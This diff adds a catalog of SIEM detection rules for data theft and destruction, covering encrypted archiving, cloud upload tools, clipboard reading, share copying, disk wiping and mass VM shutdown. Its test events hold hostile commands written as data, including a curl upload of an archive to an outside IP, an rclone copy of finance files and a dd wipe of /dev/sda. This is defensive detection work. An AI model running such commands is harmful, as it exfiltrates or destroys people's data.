@@ -1,0 +1,129 @@
+# Collection and removal of data. Format: docs/DETECTION_RULE_CATALOG.md
+defaults:
+  sources: [windows, linux]
+  event: {category: process, action: process_start, outcome: success, host: ws-021, user: alice, source_type: windows}
+rules:
+  - id: ORI-COLL-001
+    name: Archive with a password made
+    severity: high
+    confidence: 65
+    mitre: [T1560.001]
+    description: Files were packed into an archive that needs a password.
+    false_positives: Employees who send files safely.
+    investigation: See which folder was packed, and where the archive is.
+    response: Find out whether the archive left the network.
+    logic: {query: 'action:process_start,privilege_use command_line:*rar*-hp*,*rar*-p*,*7z*a*-p*,*zip*-P*,*tar*|*openssl*enc*,*tar*|*gpg*-c*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{command_line: 'rar a -hpSecret c:\temp\d.rar d:\finance', process: rar.exe}]
+        - [{command_line: '7z a -pSecret d.7z /srv/data', process: '7z', source_type: linux}]
+      quiet:
+        - [{command_line: '7z x d.7z', process: '7z.exe'}]
+  - id: ORI-COLL-002
+    name: Tool for copies to the cloud used
+    severity: high
+    confidence: 70
+    mitre: [T1567.002]
+    description: A command line tool sent files to a storage service.
+    false_positives: Backups.
+    investigation: See the destination and the size.
+    response: Stop the program, and block the destination.
+    logic:
+      query: >-
+        action:process_start,privilege_use
+        command_line:*rclone*copy*,*rclone*sync*,*megacmd*,*mega-put*,*curl*-T*http*,*curl*--upload-file*,*curl*-F*file=@*,*winscp*/command*put*,*azcopy*copy*http*,*aws*s3*cp*s3://*
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{command_line: 'rclone copy d:\finance remote:x', process: rclone.exe}]
+        - [{command_line: 'curl -T d.7z https://203.0.113.5/u', process: curl, source_type: linux}]
+      quiet:
+        - [{command_line: 'rclone version', process: rclone.exe}]
+  - id: ORI-COLL-003
+    name: Data packed and sent away
+    severity: critical
+    confidence: 85
+    mitre: [T1560.001, T1567.002]
+    description: >-
+      An archive with a password was made on a computer, and within two hours a tool sent files away.
+    false_positives: A backup job of your own.
+    investigation: Compare the size with the traffic of the computer.
+    response: Isolate the computer, and begin the process for data loss.
+    logic:
+      type: sequence
+      window_minutes: 120
+      steps:
+        - {query: 'action:process_start,privilege_use command_line:*rar*-hp*,*rar*-p*,*7z*a*-p*,*zip*-P*,*tar*|*openssl*enc*,*tar*|*gpg*-c*', by: host}
+        - {query: 'action:process_start,privilege_use command_line:*rclone*copy*,*rclone*sync*,*megacmd*,*mega-put*,*curl*-T*http*,*curl*--upload-file*,*curl*-F*file=@*,*winscp*/command*put*,*azcopy*copy*http*,*aws*s3*cp*s3://*', by: host}
+    tests:
+      fires:
+        - [{command_line: 'rar a -hpX c:\temp\d.rar d:\finance', process: rar.exe}, {after: 900, command_line: 'rclone copy c:\temp\d.rar r:x', process: rclone.exe}]
+      quiet:
+        - [{command_line: 'rclone copy c:\temp\d.rar r:x', process: rclone.exe}, {after: 900, command_line: 'rar a -hpX c:\temp\d.rar d:\finance', process: rar.exe}]
+  - id: ORI-COLL-004
+    name: Clipboard read by a script
+    severity: medium
+    confidence: 60
+    mitre: [T1115]
+    description: A command that reads the clipboard. Passwords often pass through it.
+    false_positives: Scripts of users.
+    investigation: See how often it runs.
+    response: Stop the script.
+    logic: {query: 'action:process_start command_line:*get-clipboard*,*xclip*-o*,*pbpaste*,*wl-paste*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{command_line: 'while(1){Get-Clipboard; sleep 5}', process: powershell.exe}]
+      quiet:
+        - [{command_line: 'Set-Clipboard x', process: powershell.exe}]
+  - id: ORI-COLL-005
+    name: Many files copied from a network share
+    severity: medium
+    confidence: 55
+    mitre: [T1039, T1119]
+    description: A tool copied whole folder trees from another computer.
+    false_positives: Administrators and backups.
+    investigation: See which share it was.
+    response: Ask the user.
+    logic: {query: 'action:process_start process:robocopy.exe,xcopy.exe command_line:*\\*/mir*,*\\*/e*,*\\*/s*', group_by: [host, user]}
+    tests:
+      fires:
+        - [{command_line: 'robocopy \\srv-01\finance c:\temp\f /mir', process: robocopy.exe}]
+      quiet:
+        - [{command_line: 'robocopy c:\a c:\b', process: robocopy.exe}]
+  - id: ORI-COLL-006
+    name: Disk or partition erased
+    severity: critical
+    confidence: 80
+    mitre: [T1561.001, T1561.002]
+    description: A command that overwrites or deletes a whole disk.
+    false_positives: The disposal of a computer.
+    investigation: See which disk it was.
+    response: Turn the computer off at once, to save what is left.
+    logic:
+      query: >-
+        action:process_start,privilege_use
+        command_line:*dd*if=/dev/zero*of=/dev/*,*dd*if=/dev/urandom*of=/dev/*,*format*/fs*/p:*,*clear-disk*removedata*,*mkfs*/dev/sd*
+      group_by: [host, user]
+    tests:
+      fires:
+        - [{command_line: 'dd if=/dev/zero of=/dev/sda bs=1M', process: dd, source_type: linux}]
+      quiet:
+        - [{command_line: 'dd if=/dev/zero of=/tmp/x count=1', process: dd, source_type: linux}]
+  - id: ORI-COLL-007
+    name: Many virtual machines turned off
+    severity: critical
+    confidence: 80
+    mitre: [T1489, T1486]
+    sources: [vmware_vsphere]
+    description: >-
+      Ten or more virtual machines of a VMware server were turned off within ten minutes. Ransomware
+      does this before it encrypts their disks.
+    false_positives: Planned maintenance.
+    investigation: Compare with the change calendar.
+    response: Cut the host from the network, and do not turn it off.
+    logic: {query: 'source_type:vmware_vsphere event_code:*vmpoweredoffevent*,*vmstoppingevent*', group_by: [host], threshold: 10, window_minutes: 10}
+    tests:
+      fires:
+        - [{source_type: vmware_vsphere, category: configuration, action: other, event_code: vim.event.VmPoweredOffEvent, host: vcsa, repeat: 10, every: 20}]
+      quiet:
+        - [{source_type: vmware_vsphere, category: configuration, action: other, event_code: vim.event.VmPoweredOffEvent, host: vcsa, repeat: 9, every: 20}]
